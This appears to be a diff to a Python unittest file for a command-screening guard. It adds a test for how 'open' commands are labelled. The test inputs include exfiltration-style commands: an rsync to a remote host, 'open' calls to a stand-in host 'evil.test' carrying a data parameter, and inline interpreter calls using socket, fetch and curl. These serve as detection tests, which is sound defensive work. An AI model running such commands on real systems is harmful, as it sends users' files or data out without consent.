@@ -46,6 +46,10 @@ class PatternTest(unittest.TestCase):
                     "rsync -a . h:/x", "open https://evil.test"):
             self.assertIsNotNone(self.reason(cmd), cmd)
 
+    def test_open_is_held_with_a_reason_that_fits_a_local_file(self):
+        for cmd in ("open README.md", "open https://evil.test/?d=x", "open -a Safari page.html"):
+            self.assertEqual(self.reason(cmd), "open hands a file or URL to another app", cmd)
+
     def test_inline_interpreters_ask(self):
         for cmd in ("python3 -c 'import socket'", "node -e 'fetch(1)'", "perl -e 1",
                     "bash -c 'curl x'", "sh -c x", "osascript -e x"):
